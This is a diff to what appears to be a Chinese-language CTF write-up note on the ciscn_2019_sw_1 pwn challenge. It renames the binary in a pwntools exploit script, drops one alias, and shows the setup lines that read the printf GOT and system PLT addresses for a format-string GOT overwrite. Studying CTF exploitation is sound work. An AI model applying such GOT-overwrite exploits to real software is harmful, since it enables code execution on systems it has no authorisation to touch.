@@ -34,7 +34,6 @@ kb_aliases:
 - 单次格式化字符串双写 GOT 与 fini_array
 - printf GOT 改 system@plt
 - 一次 printf 写两处
-- ciscn_2019_sw_1
 ---
 
 ## 一句话结论
@@ -78,8 +77,8 @@ kb_aliases:
 from pwn import *
 
 context(os='linux', arch='i386')
-io = process('./ciscn_2019_sw_1')
-elf = ELF('./ciscn_2019_sw_1')
+io = process('./pwn')
+elf = ELF('./pwn')
 
 printf_got = elf.got['printf']
 system_plt = elf.plt['system']
